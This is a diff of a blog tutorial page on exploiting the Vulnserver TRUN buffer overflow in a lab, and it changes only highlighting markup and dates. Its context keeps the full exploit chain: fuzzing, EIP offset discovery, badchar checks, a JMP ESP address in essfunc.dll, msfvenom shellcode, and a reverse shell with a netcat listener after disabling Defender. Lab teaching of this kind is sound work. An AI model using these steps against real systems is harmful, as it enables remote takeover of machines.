@@ -100,7 +100,7 @@
 <p>As it turns out the server requires a specific character sequence in order to crash.</p>
 <h2 id="fuzzing-for-a-crash">Fuzzing for a Crash<a class="headerlink" href="#fuzzing-for-a-crash" title="Permanent link"> </a></h2>
 <p>There are many fuzzers out there that can be used to test for buffer overflows (e.g. <a href="https://github.com/guilhermeferreira/spikepp/tree/master/SPIKE">SPIKE</a>), but we will stick to Python3 in this tutorial and use the <a href="https://boofuzz.readthedocs.io/en/stable/index.html">boofuzz</a> library.</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>$ python3 -m pip install boofuzz
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>$<span class="w"> </span>python3<span class="w"> </span>-m<span class="w"> </span>pip<span class="w"> </span>install<span class="w"> </span>boofuzz
 </code></pre></div></div></div>
 <p>The boofuzz website linked above offers a <a href="https://boofuzz.readthedocs.io/en/stable/user/quickstart.html">Quickstart tutorial</a>.</p>
 <p>The basic setup is easy enough. I have created a file <code>trun_0_boofuzz.py</code>:</p>
@@ -148,7 +148,7 @@
     <span class="n">main</span><span class="p">()</span>
 </code></pre></div></div></div>
 <p>Run the fuzzer:</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>$ python3 trun_0_boofuzz.py
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>$<span class="w"> </span>python3<span class="w"> </span>trun_0_boofuzz.py
 </code></pre></div></div></div>
 <p>The fuzzer should run for a few minutes and eventually stop executing once it detects a crash:</p>
 <p><div class="breaker breaker-image"><div class="repairman"><img alt="Fuzzer crashes the server" src="/assets/img/vulnserver_trun_00_fuzzer_result.png"/></div></div></p>
@@ -199,7 +199,7 @@
 <p><div class="breaker breaker-image"><div class="repairman"><img alt="EIP location after crash" src="/assets/img/vulnserver_trun_10_eip_after_crash.png"/></div></div></p>
 <p>We will need to figure out the exact offset between the start of our sent buffer and this stack location if we want to take control over the command flow and hijack the program.</p>
 <p>The metasploit framework comes with a convenient tool that can be used in order to generate a unique byte pattern:</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>$ msf-pattern_create -l <span class="m">4096</span>
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>$<span class="w"> </span>msf-pattern_create<span class="w"> </span>-l<span class="w"> </span><span class="m">4096</span>
 
 Aa0Aa1Aa2Aa3Aa4Aa5Aa6Aa7Aa8Aa9Ab0Ab1Ab2Ab3Ab4Ab5Ab6Ab7Ab8Ab9Ac0Ac1Ac2Ac3Ac4Ac5Ac6Ac7Ac8Ac...
 </code></pre></div></div></div>
@@ -286,9 +286,9 @@ Aa0Aa1Aa2Aa3Aa4Aa5Aa6Aa7Aa8Aa9Ab0Ab1Ab2Ab3Ab4Ab5Ab6Ab7Ab8Ab9Ac0Ac1Ac2Ac3Ac4Ac5Ac
 <p>After running this program we can once again check the value of the EIP on crash:</p>
 <p><strong>EIP value on crash:</strong> 6F43386F</p>
 <p>Now we can determine the exact offset using another metasploit tool:</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>$ msf-pattern_offset -l <span class="m">4096</span> -q 6F43386F
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>$<span class="w"> </span>msf-pattern_offset<span class="w"> </span>-l<span class="w"> </span><span class="m">4096</span><span class="w"> </span>-q<span class="w"> </span>6F43386F
 
-<span class="o">[</span>*<span class="o">]</span> Exact match at offset <span class="m">2005</span>
+<span class="o">[</span>*<span class="o">]</span><span class="w"> </span>Exact<span class="w"> </span>match<span class="w"> </span>at<span class="w"> </span>offset<span class="w"> </span><span class="m">2005</span>
 </code></pre></div></div></div>
 <p>Let us confirm that we have control over the EIP:</p>
 <div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code><span class="ch">#!/usr/bin/env python3</span>
@@ -395,11 +395,11 @@ Aa0Aa1Aa2Aa3Aa4Aa5Aa6Aa7Aa8Aa9Ab0Ab1Ab2Ab3Ab4Ab5Ab6Ab7Ab8Ab9Ac0Ac1Ac2Ac3Ac4Ac5Ac
 <p>Once the server is in the crashed state you will find the badchar test string after the EIP overwrite:</p>
 <p><div class="breaker breaker-image"><div class="repairman"><img alt="Badchar test string" src="/assets/img/vulnserver_trun_20_badchars.png"/></div></div></p>
 <p>Copy the stack address where our badchar test string starts:</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>0111F9CC   <span class="m">04030201</span> 
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>0111F9CC<span class="w">   </span><span class="m">04030201</span><span class="w"> </span>
 </code></pre></div></div></div>
 <p>This address will differ with each execution, so the above address is just an example. Leave the server in the crashed state.</p>
 <p>Use this mona command in order to compare our exported badchars file with the stack content:</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>!mona compare -f Y:<span class="se">\b</span>adchars.bin -a 0111F9CC
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>!mona<span class="w"> </span>compare<span class="w"> </span>-f<span class="w"> </span>Y:<span class="se">\b</span>adchars.bin<span class="w"> </span>-a<span class="w"> </span>0111F9CC
 </code></pre></div></div></div>
 <p><div class="breaker breaker-image"><div class="repairman"><img alt="Badchar mona compare" src="/assets/img/vulnserver_trun_21_badchars_mona_command.png"/></div></div></p>
 <p>Mona will report that the comparison between file and stack content found no modifications:</p>
@@ -416,34 +416,34 @@ Aa0Aa1Aa2Aa3Aa4Aa5Aa6Aa7Aa8Aa9Ab0Ab1Ab2Ab3Ab4Ab5Ab6Ab7Ab8Ab9Ac0Ac1Ac2Ac3Ac4Ac5Ac
 <p>The ESP register is the more convenient choice. We can put our shellcode right after the <code>BBBB</code> and perform a jump to ESP (the address stored in the ESP register).</p>
 <p>In order to perform this little maneuver, we will need to find a code snippet with a static address that performs a <code>JMP ESP</code> instruction. If we jump to the start of that <code>JMP ESP</code> instruction, then the program will execute it and we end up right back on the stack in the <code>CCCC</code> section. Everything there (starting with the C's) will then be executed.</p>
 <p>Another useful metasploit tool allows us to figure out the byte value of that x86 instruction:</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>$ msf-nasm_shell
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>$<span class="w"> </span>msf-nasm_shell
 
-nasm &gt; jmp esp
-<span class="m">00000000</span> FFE4 jmp esp
+nasm<span class="w"> </span>&gt;<span class="w"> </span>jmp<span class="w"> </span>esp
+<span class="m">00000000</span><span class="w"> </span>FFE4<span class="w"> </span>jmp<span class="w"> </span>esp
 </code></pre></div></div></div>
 <p>Mona allows us to find possible candidates where we might find that byte snippet <code>FFE4</code>:</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>!mona modules
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>!mona<span class="w"> </span>modules
 </code></pre></div></div></div>
 <p><div class="breaker breaker-image"><div class="repairman"><img alt="Mona modules" src="/assets/img/vulnserver_trun_30_mona_modules.png"/></div></div></p>
 <p>Modules where most of the protections are disabled ("False") are preferable. This leaves us with <code>essfunc.dll</code> and the main binary <code>vulnserver.exe</code>.</p>
 <p>We can once again use Mona in order to scan these modules for our desired byte sequence <code>FFE4</code>.</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>!mona find -s <span class="s2">"\xff\xe4"</span> -m <span class="s2">"vulnserver.exe"</span>
-found <span class="m">0</span> pointers
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>!mona<span class="w"> </span>find<span class="w"> </span>-s<span class="w"> </span><span class="s2">"\xff\xe4"</span><span class="w"> </span>-m<span class="w"> </span><span class="s2">"vulnserver.exe"</span>
+found<span class="w"> </span><span class="m">0</span><span class="w"> </span>pointers
 </code></pre></div></div></div>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>!mona find -s <span class="s2">"\xff\xe4"</span> -m <span class="s2">"essfunc.dll"</span>
-found <span class="m">9</span> pointers
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>!mona<span class="w"> </span>find<span class="w"> </span>-s<span class="w"> </span><span class="s2">"\xff\xe4"</span><span class="w"> </span>-m<span class="w"> </span><span class="s2">"essfunc.dll"</span>
+found<span class="w"> </span><span class="m">9</span><span class="w"> </span>pointers
 </code></pre></div></div></div>
 <p>The main binary is a bust, but <code>essfunc.dll</code> has 9 possible candidates.</p>
 <p><div class="breaker breaker-image"><div class="repairman"><img alt="JMP ESP candidates" src="/assets/img/vulnserver_trun_31_possible_jmp_esp.png"/></div></div></p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>0x625011af : <span class="s2">"\xff\xe4"</span> <span class="p">|</span>  <span class="o">{</span>PAGE_EXECUTE_READ<span class="o">}</span> <span class="o">[</span>essfunc.dll<span class="o">]</span> ASLR: False, Rebase: False, SafeSEH: False, OS: False, v-1.0- <span class="o">(</span>C:<span class="se">\U</span>sers<span class="se">\I</span>EUser<span class="se">\D</span>esktop<span class="se">\e</span>ssfunc.dll<span class="o">)</span>
-0x625011bb : <span class="s2">"\xff\xe4"</span> <span class="p">|</span>  <span class="o">{</span>PAGE_EXECUTE_READ<span class="o">}</span> <span class="o">[</span>essfunc.dll<span class="o">]</span> ASLR: False, Rebase: False, SafeSEH: False, OS: False, v-1.0- <span class="o">(</span>C:<span class="se">\U</span>sers<span class="se">\I</span>EUser<span class="se">\D</span>esktop<span class="se">\e</span>ssfunc.dll<span class="o">)</span>
-0x625011c7 : <span class="s2">"\xff\xe4"</span> <span class="p">|</span>  <span class="o">{</span>PAGE_EXECUTE_READ<span class="o">}</span> <span class="o">[</span>essfunc.dll<span class="o">]</span> ASLR: False, Rebase: False, SafeSEH: False, OS: False, v-1.0- <span class="o">(</span>C:<span class="se">\U</span>sers<span class="se">\I</span>EUser<span class="se">\D</span>esktop<span class="se">\e</span>ssfunc.dll<span class="o">)</span>
-0x625011d3 : <span class="s2">"\xff\xe4"</span> <span class="p">|</span>  <span class="o">{</span>PAGE_EXECUTE_READ<span class="o">}</span> <span class="o">[</span>essfunc.dll<span class="o">]</span> ASLR: False, Rebase: False, SafeSEH: False, OS: False, v-1.0- <span class="o">(</span>C:<span class="se">\U</span>sers<span class="se">\I</span>EUser<span class="se">\D</span>esktop<span class="se">\e</span>ssfunc.dll<span class="o">)</span>
-0x625011df : <span class="s2">"\xff\xe4"</span> <span class="p">|</span>  <span class="o">{</span>PAGE_EXECUTE_READ<span class="o">}</span> <span class="o">[</span>essfunc.dll<span class="o">]</span> ASLR: False, Rebase: False, SafeSEH: False, OS: False, v-1.0- <span class="o">(</span>C:<span class="se">\U</span>sers<span class="se">\I</span>EUser<span class="se">\D</span>esktop<span class="se">\e</span>ssfunc.dll<span class="o">)</span>
-0x625011eb : <span class="s2">"\xff\xe4"</span> <span class="p">|</span>  <span class="o">{</span>PAGE_EXECUTE_READ<span class="o">}</span> <span class="o">[</span>essfunc.dll<span class="o">]</span> ASLR: False, Rebase: False, SafeSEH: False, OS: False, v-1.0- <span class="o">(</span>C:<span class="se">\U</span>sers<span class="se">\I</span>EUser<span class="se">\D</span>esktop<span class="se">\e</span>ssfunc.dll<span class="o">)</span>
-0x625011f7 : <span class="s2">"\xff\xe4"</span> <span class="p">|</span>  <span class="o">{</span>PAGE_EXECUTE_READ<span class="o">}</span> <span class="o">[</span>essfunc.dll<span class="o">]</span> ASLR: False, Rebase: False, SafeSEH: False, OS: False, v-1.0- <span class="o">(</span>C:<span class="se">\U</span>sers<span class="se">\I</span>EUser<span class="se">\D</span>esktop<span class="se">\e</span>ssfunc.dll<span class="o">)</span>
-0x62501203 : <span class="s2">"\xff\xe4"</span> <span class="p">|</span> ascii <span class="o">{</span>PAGE_EXECUTE_READ<span class="o">}</span> <span class="o">[</span>essfunc.dll<span class="o">]</span> ASLR: False, Rebase: False, SafeSEH: False, OS: False, v-1.0- <span class="o">(</span>C:<span class="se">\U</span>sers<span class="se">\I</span>EUser<span class="se">\D</span>esktop<span class="se">\e</span>ssfunc.dll<span class="o">)</span>
-0x62501205 : <span class="s2">"\xff\xe4"</span> <span class="p">|</span> ascii <span class="o">{</span>PAGE_EXECUTE_READ<span class="o">}</span> <span class="o">[</span>essfunc.dll<span class="o">]</span> ASLR: False, Rebase: False, SafeSEH: False, OS: False, v-1.0- <span class="o">(</span>C:<span class="se">\U</span>sers<span class="se">\I</span>EUser<span class="se">\D</span>esktop<span class="se">\e</span>ssfunc.dll<span class="o">)</span>
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>0x625011af<span class="w"> </span>:<span class="w"> </span><span class="s2">"\xff\xe4"</span><span class="w"> </span><span class="p">|</span><span class="w">  </span><span class="o">{</span>PAGE_EXECUTE_READ<span class="o">}</span><span class="w"> </span><span class="o">[</span>essfunc.dll<span class="o">]</span><span class="w"> </span>ASLR:<span class="w"> </span>False,<span class="w"> </span>Rebase:<span class="w"> </span>False,<span class="w"> </span>SafeSEH:<span class="w"> </span>False,<span class="w"> </span>OS:<span class="w"> </span>False,<span class="w"> </span>v-1.0-<span class="w"> </span><span class="o">(</span>C:<span class="se">\U</span>sers<span class="se">\I</span>EUser<span class="se">\D</span>esktop<span class="se">\e</span>ssfunc.dll<span class="o">)</span>
+0x625011bb<span class="w"> </span>:<span class="w"> </span><span class="s2">"\xff\xe4"</span><span class="w"> </span><span class="p">|</span><span class="w">  </span><span class="o">{</span>PAGE_EXECUTE_READ<span class="o">}</span><span class="w"> </span><span class="o">[</span>essfunc.dll<span class="o">]</span><span class="w"> </span>ASLR:<span class="w"> </span>False,<span class="w"> </span>Rebase:<span class="w"> </span>False,<span class="w"> </span>SafeSEH:<span class="w"> </span>False,<span class="w"> </span>OS:<span class="w"> </span>False,<span class="w"> </span>v-1.0-<span class="w"> </span><span class="o">(</span>C:<span class="se">\U</span>sers<span class="se">\I</span>EUser<span class="se">\D</span>esktop<span class="se">\e</span>ssfunc.dll<span class="o">)</span>
+0x625011c7<span class="w"> </span>:<span class="w"> </span><span class="s2">"\xff\xe4"</span><span class="w"> </span><span class="p">|</span><span class="w">  </span><span class="o">{</span>PAGE_EXECUTE_READ<span class="o">}</span><span class="w"> </span><span class="o">[</span>essfunc.dll<span class="o">]</span><span class="w"> </span>ASLR:<span class="w"> </span>False,<span class="w"> </span>Rebase:<span class="w"> </span>False,<span class="w"> </span>SafeSEH:<span class="w"> </span>False,<span class="w"> </span>OS:<span class="w"> </span>False,<span class="w"> </span>v-1.0-<span class="w"> </span><span class="o">(</span>C:<span class="se">\U</span>sers<span class="se">\I</span>EUser<span class="se">\D</span>esktop<span class="se">\e</span>ssfunc.dll<span class="o">)</span>
+0x625011d3<span class="w"> </span>:<span class="w"> </span><span class="s2">"\xff\xe4"</span><span class="w"> </span><span class="p">|</span><span class="w">  </span><span class="o">{</span>PAGE_EXECUTE_READ<span class="o">}</span><span class="w"> </span><span class="o">[</span>essfunc.dll<span class="o">]</span><span class="w"> </span>ASLR:<span class="w"> </span>False,<span class="w"> </span>Rebase:<span class="w"> </span>False,<span class="w"> </span>SafeSEH:<span class="w"> </span>False,<span class="w"> </span>OS:<span class="w"> </span>False,<span class="w"> </span>v-1.0-<span class="w"> </span><span class="o">(</span>C:<span class="se">\U</span>sers<span class="se">\I</span>EUser<span class="se">\D</span>esktop<span class="se">\e</span>ssfunc.dll<span class="o">)</span>
+0x625011df<span class="w"> </span>:<span class="w"> </span><span class="s2">"\xff\xe4"</span><span class="w"> </span><span class="p">|</span><span class="w">  </span><span class="o">{</span>PAGE_EXECUTE_READ<span class="o">}</span><span class="w"> </span><span class="o">[</span>essfunc.dll<span class="o">]</span><span class="w"> </span>ASLR:<span class="w"> </span>False,<span class="w"> </span>Rebase:<span class="w"> </span>False,<span class="w"> </span>SafeSEH:<span class="w"> </span>False,<span class="w"> </span>OS:<span class="w"> </span>False,<span class="w"> </span>v-1.0-<span class="w"> </span><span class="o">(</span>C:<span class="se">\U</span>sers<span class="se">\I</span>EUser<span class="se">\D</span>esktop<span class="se">\e</span>ssfunc.dll<span class="o">)</span>
+0x625011eb<span class="w"> </span>:<span class="w"> </span><span class="s2">"\xff\xe4"</span><span class="w"> </span><span class="p">|</span><span class="w">  </span><span class="o">{</span>PAGE_EXECUTE_READ<span class="o">}</span><span class="w"> </span><span class="o">[</span>essfunc.dll<span class="o">]</span><span class="w"> </span>ASLR:<span class="w"> </span>False,<span class="w"> </span>Rebase:<span class="w"> </span>False,<span class="w"> </span>SafeSEH:<span class="w"> </span>False,<span class="w"> </span>OS:<span class="w"> </span>False,<span class="w"> </span>v-1.0-<span class="w"> </span><span class="o">(</span>C:<span class="se">\U</span>sers<span class="se">\I</span>EUser<span class="se">\D</span>esktop<span class="se">\e</span>ssfunc.dll<span class="o">)</span>
+0x625011f7<span class="w"> </span>:<span class="w"> </span><span class="s2">"\xff\xe4"</span><span class="w"> </span><span class="p">|</span><span class="w">  </span><span class="o">{</span>PAGE_EXECUTE_READ<span class="o">}</span><span class="w"> </span><span class="o">[</span>essfunc.dll<span class="o">]</span><span class="w"> </span>ASLR:<span class="w"> </span>False,<span class="w"> </span>Rebase:<span class="w"> </span>False,<span class="w"> </span>SafeSEH:<span class="w"> </span>False,<span class="w"> </span>OS:<span class="w"> </span>False,<span class="w"> </span>v-1.0-<span class="w"> </span><span class="o">(</span>C:<span class="se">\U</span>sers<span class="se">\I</span>EUser<span class="se">\D</span>esktop<span class="se">\e</span>ssfunc.dll<span class="o">)</span>
+0x62501203<span class="w"> </span>:<span class="w"> </span><span class="s2">"\xff\xe4"</span><span class="w"> </span><span class="p">|</span><span class="w"> </span>ascii<span class="w"> </span><span class="o">{</span>PAGE_EXECUTE_READ<span class="o">}</span><span class="w"> </span><span class="o">[</span>essfunc.dll<span class="o">]</span><span class="w"> </span>ASLR:<span class="w"> </span>False,<span class="w"> </span>Rebase:<span class="w"> </span>False,<span class="w"> </span>SafeSEH:<span class="w"> </span>False,<span class="w"> </span>OS:<span class="w"> </span>False,<span class="w"> </span>v-1.0-<span class="w"> </span><span class="o">(</span>C:<span class="se">\U</span>sers<span class="se">\I</span>EUser<span class="se">\D</span>esktop<span class="se">\e</span>ssfunc.dll<span class="o">)</span>
+0x62501205<span class="w"> </span>:<span class="w"> </span><span class="s2">"\xff\xe4"</span><span class="w"> </span><span class="p">|</span><span class="w"> </span>ascii<span class="w"> </span><span class="o">{</span>PAGE_EXECUTE_READ<span class="o">}</span><span class="w"> </span><span class="o">[</span>essfunc.dll<span class="o">]</span><span class="w"> </span>ASLR:<span class="w"> </span>False,<span class="w"> </span>Rebase:<span class="w"> </span>False,<span class="w"> </span>SafeSEH:<span class="w"> </span>False,<span class="w"> </span>OS:<span class="w"> </span>False,<span class="w"> </span>v-1.0-<span class="w"> </span><span class="o">(</span>C:<span class="se">\U</span>sers<span class="se">\I</span>EUser<span class="se">\D</span>esktop<span class="se">\e</span>ssfunc.dll<span class="o">)</span>
 </code></pre></div></div></div>
 <p>In order to be usable, an address must not contain any of our found badchars. But it does not look like any of these addresses contain any badchars. They should all be usable.</p>
 <p>So I went with the first one.</p>
@@ -510,19 +510,19 @@ found <span class="m">9</span> pointers
 <p>Before we send ourselves a reverse shell it is often a good idea to run a simpler shellcode first in order to make sure we have not missed anything.</p>
 <p>A popular target is the notorious Windows calculator.</p>
 <p>You can use (once again) a metasploit tool named msfvenom in order to create this payload:</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>$ msfvenom -p windows/exec <span class="nv">CMD</span><span class="o">=</span>calc.exe -b <span class="s1">'\x00\x0A'</span> -f python -v payload
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>$<span class="w"> </span>msfvenom<span class="w"> </span>-p<span class="w"> </span>windows/exec<span class="w"> </span><span class="nv">CMD</span><span class="o">=</span>calc.exe<span class="w"> </span>-b<span class="w"> </span><span class="s1">'\x00\x0A'</span><span class="w"> </span>-f<span class="w"> </span>python<span class="w"> </span>-v<span class="w"> </span>payload
 
-<span class="o">[</span>-<span class="o">]</span> No platform was selected, choosing Msf::Module::Platform::Windows from the payload
-<span class="o">[</span>-<span class="o">]</span> No arch selected, selecting arch: x86 from the payload
-Found <span class="m">11</span> compatible encoders
-Attempting to encode payload with <span class="m">1</span> iterations of x86/shikata_ga_nai
-x86/shikata_ga_nai succeeded with size <span class="m">220</span> <span class="o">(</span><span class="nv">iteration</span><span class="o">=</span><span class="m">0</span><span class="o">)</span>
-x86/shikata_ga_nai chosen with final size <span class="m">220</span>
-Payload size: <span class="m">220</span> bytes
-Final size of python file: <span class="m">1180</span> bytes
-<span class="nv">payload</span> <span class="o">=</span>  b<span class="s2">""</span>
-<span class="nv">payload</span> <span class="o">+=</span> b<span class="s2">"\xdb\xc1\xbf\x08\x54\xa2\x44\xd9\x74\x24\xf4\x5a"</span>
-<span class="nv">payload</span> <span class="o">+=</span> b<span class="s2">"\x29\xc9\xb1\x31\x31\x7a\x18\x83\xea\xfc\x03\x7a"</span>
+<span class="o">[</span>-<span class="o">]</span><span class="w"> </span>No<span class="w"> </span>platform<span class="w"> </span>was<span class="w"> </span>selected,<span class="w"> </span>choosing<span class="w"> </span>Msf::Module::Platform::Windows<span class="w"> </span>from<span class="w"> </span>the<span class="w"> </span>payload
+<span class="o">[</span>-<span class="o">]</span><span class="w"> </span>No<span class="w"> </span>arch<span class="w"> </span>selected,<span class="w"> </span>selecting<span class="w"> </span>arch:<span class="w"> </span>x86<span class="w"> </span>from<span class="w"> </span>the<span class="w"> </span>payload
+Found<span class="w"> </span><span class="m">11</span><span class="w"> </span>compatible<span class="w"> </span>encoders
+Attempting<span class="w"> </span>to<span class="w"> </span>encode<span class="w"> </span>payload<span class="w"> </span>with<span class="w"> </span><span class="m">1</span><span class="w"> </span>iterations<span class="w"> </span>of<span class="w"> </span>x86/shikata_ga_nai
+x86/shikata_ga_nai<span class="w"> </span>succeeded<span class="w"> </span>with<span class="w"> </span>size<span class="w"> </span><span class="m">220</span><span class="w"> </span><span class="o">(</span><span class="nv">iteration</span><span class="o">=</span><span class="m">0</span><span class="o">)</span>
+x86/shikata_ga_nai<span class="w"> </span>chosen<span class="w"> </span>with<span class="w"> </span>final<span class="w"> </span>size<span class="w"> </span><span class="m">220</span>
+Payload<span class="w"> </span>size:<span class="w"> </span><span class="m">220</span><span class="w"> </span>bytes
+Final<span class="w"> </span>size<span class="w"> </span>of<span class="w"> </span>python<span class="w"> </span>file:<span class="w"> </span><span class="m">1180</span><span class="w"> </span>bytes
+<span class="nv">payload</span><span class="w"> </span><span class="o">=</span><span class="w">  </span>b<span class="s2">""</span>
+<span class="nv">payload</span><span class="w"> </span><span class="o">+=</span><span class="w"> </span>b<span class="s2">"\xdb\xc1\xbf\x08\x54\xa2\x44\xd9\x74\x24\xf4\x5a"</span>
+<span class="nv">payload</span><span class="w"> </span><span class="o">+=</span><span class="w"> </span>b<span class="s2">"\x29\xc9\xb1\x31\x31\x7a\x18\x83\xea\xfc\x03\x7a"</span>
 <span class="c1"># ...</span>
 </code></pre></div></div></div>
 <p>Please note that we gave msfvenom our badchars via the <code>-b</code> parameter.</p>
@@ -608,14 +608,14 @@ Final size of python file: <span class="m">1180</span> bytes
 <h2 id="reverse-shell">Reverse Shell<a class="headerlink" href="#reverse-shell" title="Permanent link"> </a></h2>
 <p>Before you do this, make sure you still have Defender completely deactivated. Defender usually detects the vanilla msfvenom reverse shells.</p>
 <p>Here is the msfvenom command for generating a common reverse shell:</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>$ msfvenom -p windows/shell_reverse_tcp <span class="nv">LHOST</span><span class="o">=</span><span class="m">10</span>.0.2.79 <span class="nv">LPORT</span><span class="o">=</span><span class="m">53</span> -f py -v payload -e x86/shikata_ga_nai -b <span class="s1">'\x00\x0A'</span> <span class="nv">EXITFUNC</span><span class="o">=</span>thread
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>$<span class="w"> </span>msfvenom<span class="w"> </span>-p<span class="w"> </span>windows/shell_reverse_tcp<span class="w"> </span><span class="nv">LHOST</span><span class="o">=</span><span class="m">10</span>.0.2.79<span class="w"> </span><span class="nv">LPORT</span><span class="o">=</span><span class="m">53</span><span class="w"> </span>-f<span class="w"> </span>py<span class="w"> </span>-v<span class="w"> </span>payload<span class="w"> </span>-e<span class="w"> </span>x86/shikata_ga_nai<span class="w"> </span>-b<span class="w"> </span><span class="s1">'\x00\x0A'</span><span class="w"> </span><span class="nv">EXITFUNC</span><span class="o">=</span>thread
 </code></pre></div></div></div>
 <p>Once again we give msfvenom our badchars via the <code>-b</code> parameter. Also we use <code>EXITFUNC=thread</code>, this allows the server to recover from our command execution instead of crashing every time.</p>
 <p>Here <code>10.0.2.79</code> is the IP address of your attacker VM and <code>53</code> is the listening port of your netcat listener.</p>
 <p>On your attacker VM listen for a reverse shell:</p>
-<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>$ sudo nc -vlnp <span class="m">53</span>
-<span class="o">[</span>sudo<span class="o">]</span> password <span class="k">for</span> kali: 
-listening on <span class="o">[</span>any<span class="o">]</span> <span class="m">53</span> ...
+<div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code>$<span class="w"> </span>sudo<span class="w"> </span>nc<span class="w"> </span>-vlnp<span class="w"> </span><span class="m">53</span>
+<span class="o">[</span>sudo<span class="o">]</span><span class="w"> </span>password<span class="w"> </span><span class="k">for</span><span class="w"> </span>kali:<span class="w"> </span>
+listening<span class="w"> </span>on<span class="w"> </span><span class="o">[</span>any<span class="o">]</span><span class="w"> </span><span class="m">53</span><span class="w"> </span>...
 </code></pre></div></div></div>
 <p>Adapt the script:</p>
 <div class="breaker"><div class="repairman"><div class="highlight"><pre><span></span><code><span class="ch">#!/usr/bin/env python3</span>
@@ -720,12 +720,12 @@ listening on <span class="o">[</span>any<span class="o">]</span> <span class="m"
                             </span>
                         </section>
                         <section class="article-meta-section">
-                            <span style="margin-right:1em;"><strong><i class="fas fa-fw fa-calendar-alt" aria-hidden="true"></i> Published:</strong> <time datetime="2021-09-07 16:01:00">September 07, 2021</time></span>
+                            <span style="margin-right:1em;"><strong><i class="fas fa-fw fa-calendar-alt" aria-hidden="true"></i> Published:</strong> <time datetime="2021-09-07 12:01:00-04:00">September 07, 2021</time></span>
                     
                         </section> 
                         <section class="article-meta-section">
                             
-                            <span><strong><i class="fas fa-fw fa-calendar-alt" aria-hidden="true"></i> Last Updated:</strong> <time datetime="2021-09-07 16:01:00">September 07, 2021</time></span>
+                            <span><strong><i class="fas fa-fw fa-calendar-alt" aria-hidden="true"></i> Last Updated:</strong> <time datetime="2021-09-07 12:01:00-04:00">September 07, 2021</time></span>
                         </section>
                     </div>
                 </article>
@@ -738,7 +738,7 @@ listening on <span class="o">[</span>any<span class="o">]</span> <span class="m"
     <!--<li><a href="/feed.xml"><i class="fas fa-fw fa-rss-square" aria-hidden="true"></i> Feed</a></li>-->
     <li><a href="https://twitter.com/cybercereals" rel="nofollow noopener noreferrer"><i class="fab fa-fw fa-twitter" aria-hidden="true"></i> Twitter</a></li>
 </ul>
-<div class="copyright-notice">© 2021 secoats</div>
+<div class="copyright-notice">© 2021-2026 secoats</div>
                     </div>
                 </footer>
             </div>
